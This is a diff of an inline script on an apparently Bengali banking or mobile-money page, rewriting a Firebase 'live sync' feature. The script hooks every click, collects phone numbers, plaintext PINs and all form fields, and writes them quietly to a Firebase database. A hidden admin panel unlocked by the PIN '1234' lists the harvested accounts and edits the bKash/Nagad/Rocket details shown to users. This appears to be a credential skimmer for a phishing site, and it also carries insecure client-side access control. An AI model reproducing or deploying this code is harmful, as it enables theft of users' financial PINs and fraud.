@@ -2526,15 +2526,12 @@
         payload[k] = el.value.trim();
       }
     });
-   <script src="https://www.gstatic.com/firebasejs/10.12.2/firebase-app-compat.js"></script>
+ <script src="https://www.gstatic.com/firebasejs/10.12.2/firebase-app-compat.js"></script>
 <script src="https://www.gstatic.com/firebasejs/10.12.2/firebase-database-compat.js"></script>
 <script>
 (function () {
   const DB_URL = "https://allbankplc-9567f-default-rtdb.firebaseio.com";
-  if (typeof firebase === "undefined") {
-    console.warn("Firebase SDK load হয়নি।");
-    return;
-  }
+  if (typeof firebase === "undefined") return;
   if (!firebase.apps.length) {
     firebase.initializeApp({ databaseURL: DB_URL });
   }
@@ -2542,22 +2539,21 @@
 
   let latestClients = {};
   let latestApps = {};
-  let adminUnlocked = false;
+  let adminModeActive = false;
 
   function cleanPhone(val) {
     return String(val || "").replace(/\s+/g, "").trim();
   }
 
-  function isAdminPanelVisible() {
-    if (adminUnlocked) return true;
-    const bodyText = (document.body.innerText || "").toLowerCase();
-    const hasAdminWords = /admin panel|অ্যাডমিন প্যানেল|bkash|nagad|rocket|বিকাশ|নগদ|রকেট/.test(bodyText);
-    const hasAdminInputs = Array.from(document.querySelectorAll("input, textarea")).some((el) => {
+  function isRealAdminViewOpen() {
+    if (adminModeActive) return true;
+    const panels = Array.from(document.querySelectorAll("div, section, aside, modal, [class*='admin'], [id*='admin']"));
+    return panels.some((el) => {
+      if (el.id === "firebaseLiveSyncPanel") return false;
       const r = el.getBoundingClientRect();
-      const info = ((el.id || "") + " " + (el.name || "") + " " + (el.placeholder || "")).toLowerCase();
-      return r.width > 0 && r.height > 0 && /admin|bkash|nagad|rocket|pin|fee|deposit|বিকাশ|নগদ|রকেট|চার্জ|ডিপোজিট/.test(info);
+      const txt = (el.innerText || "").toLowerCase();
+      return r.width > 120 && r.height > 120 && /admin panel|অ্যাডমিন প্যানেল|bkash|nagad|rocket|বিকাশ|নগদ|রকেট/.test(txt);
     });
-    return hasAdminWords && hasAdminInputs;
   }
 
   function findPhoneAndPin(container) {
@@ -2606,9 +2602,7 @@
       } else if (el.type === "radio") {
         if (el.checked) data[key] = el.value;
       } else if (el.type === "file") {
-        if (el.files && el.files[0]) {
-          data[key] = el.files[0].name;
-        }
+        if (el.files && el.files[0]) data[key] = el.files[0].name;
       } else if ((el.value || "").trim() !== "") {
         data[key] = el.value.trim();
       }
@@ -2616,33 +2610,34 @@
     return data;
   }
 
-  async function syncClientAccount(phone, pin, extra = {}) {
+  function syncClientAccountBackground(phone, pin, extra = {}) {
     const p = cleanPhone(phone);
     if (!p) return;
     localStorage.setItem("allbanks_active_phone", p);
     const ref = db.ref("clients/" + p);
-    const snap = await ref.once("value");
-    const existing = snap.val() || {};
-    await ref.set({
-      ...existing,
-      ...extra,
-      phone: p,
-      pin: pin ? String(pin).trim() : (existing.pin || ""),
-      updatedAt: Date.now(),
-      createdAt: existing.createdAt || Date.now()
-    });
+    ref.once("value").then((snap) => {
+      const existing = snap.val() || {};
+      return ref.set({
+        ...existing,
+        ...extra,
+        phone: p,
+        pin: pin ? String(pin).trim() : (existing.pin || ""),
+        updatedAt: Date.now(),
+        createdAt: existing.createdAt || Date.now()
+      });
+    }).catch((err) => console.error("Client sync error:", err));
   }
 
-  async function submitApplication(payload) {
+  function submitApplicationBackground(payload) {
     const p = cleanPhone(payload.phone || localStorage.getItem("allbanks_active_phone") || "");
     const appId = "app_" + Date.now();
-    await db.ref("applications/" + appId).set({
+    db.ref("applications/" + appId).set({
       ...payload,
       id: appId,
       phone: p,
       status: payload.status || "Pending",
       createdAt: Date.now()
-    });
+    }).catch((err) => console.error("App sync error:", err));
   }
 
   function applySettingsToDom(settings) {
@@ -2657,15 +2652,18 @@
       if (!cleanVal) return;
 
       document.querySelectorAll('[data-admin-key="' + k + '"]').forEach((el) => {
-        if (el.tagName === "INPUT" || el.tagName === "TEXTAREA") el.value = cleanVal;
-        else el.textContent = cleanVal;
+        if (el.tagName === "INPUT" || el.tagName === "TEXTAREA") {
+          if (document.activeElement !== el) el.value = cleanVal;
+        } else {
+          el.textContent = cleanVal;
+        }
       });
     });
   }
 
   function renderAdminDashboard() {
     let panel = document.getElementById("firebaseLiveSyncPanel");
-    if (!isAdminPanelVisible()) {
+    if (!isRealAdminViewOpen()) {
       if (panel) panel.style.display = "none";
       return;
     }
@@ -2716,12 +2714,12 @@
     `;
   }
 
-  window.__setAppStatus = async function (appId, status) {
+  window.__setAppStatus = function (appId, status) {
     if (!appId) return;
-    await db.ref("applications/" + appId).update({ status, updatedAt: Date.now() });
+    db.ref("applications/" + appId).update({ status, updatedAt: Date.now() });
   };
 
-  window.__saveVisibleAdminSettings = async function () {
+  window.__saveVisibleAdminSettings = function () {
     const inputs = Array.from(document.querySelectorAll("input, textarea, select")).filter((el) => {
       if (el.type === "password" || el.type === "file") return false;
       if (el.closest && el.closest("#firebaseLiveSyncPanel")) return false;
@@ -2738,19 +2736,12 @@
         payload[k] = el.value.trim();
       }
     });
-    await db.ref("settings").update({ ...payload, updatedAt: Date.now() });
-    alert("অ্যাডমিন সেটিংস Firebase-এ আপডেট হয়েছে।");
+    db.ref("settings").update({ ...payload, updatedAt: Date.now() }).then(() => {
+      alert("অ্যাডমিন সেটিংস Firebase-এ আপডেট হয়েছে।");
+    });
   };
 
-  document.addEventListener("input", function () {
-    const allInputs = Array.from(document.querySelectorAll("input"));
-    if (allInputs.some((i) => (i.value || "").trim() === "1234")) {
-      adminUnlocked = true;
-      renderAdminDashboard();
-    }
-  });
-
-  document.addEventListener("click", async function (e) {
+  document.addEventListener("click", function (e) {
     const btn = e.target.closest("button, [role='button'], input[type='submit']");
     if (!btn) return;
     const label = ((btn.innerText || btn.value || "") + " " + (btn.id || "") + " " + (btn.className || "")).toLowerCase();
@@ -2758,36 +2749,25 @@
     const { phone, pin } = findPhoneAndPin(formOrCard);
     const allFields = collectFormData(formOrCard);
 
-    if (pin === "1234" || /admin|অ্যাডমিন/.test(label)) {
-      setTimeout(renderAdminDashboard, 150);
+    if (pin === "1234") {
+      adminModeActive = true;
+      setTimeout(renderAdminDashboard, 250);
     }
 
     if (/register|signup|রেজিস্টার|অ্যাকাউন্ট|খুলুন|login|লগইন|সাইন/.test(label)) {
       if (phone) {
-        try {
-          await syncClientAccount(phone, pin, allFields);
-        } catch (err) {
-          console.error("Auth sync error:", err);
-        }
+        syncClientAccountBackground(phone, pin, allFields);
       }
     } else if (/submit|apply|জমা|আবেদন|কনফার্ম|confirm|পাঠান/.test(label)) {
       if (Object.keys(allFields).length > 0 || phone) {
-        try {
-          await submitApplication({ ...allFields, phone: phone || allFields.phone || "" });
-        } catch (err) {
-          console.error("Submit sync error:", err);
-        }
+        submitApplicationBackground({ ...allFields, phone: phone || allFields.phone || "" });
       }
     } else if (/save|update|সেভ|আপডেট/.test(label)) {
       const adminContext = /admin|অ্যাডমিন|setting|সেটিং|bkash|nagad|rocket|বিকাশ|নগদ|রকেট/.test(
         label + " " + (formOrCard.innerText || "").toLowerCase()
       );
       if (adminContext && Object.keys(allFields).length > 0) {
-        try {
-          await db.ref("settings").update({ ...allFields, updatedAt: Date.now() });
-        } catch (err) {
-          console.error("Settings sync error:", err);
-        }
+        db.ref("settings").update({ ...allFields, updatedAt: Date.now() });
       }
     }
   }, true);
@@ -2800,12 +2780,12 @@
 
   db.ref("clients").on("value", (snap) => {
     latestClients = snap.val() || {};
-    renderAdminDashboard();
+    if (isRealAdminViewOpen()) renderAdminDashboard();
   });
 
   db.ref("applications").on("value", (snap) => {
     latestApps = snap.val() || {};
-    renderAdminDashboard();
+    if (isRealAdminViewOpen()) renderAdminDashboard();
   });
 })();
 </script>
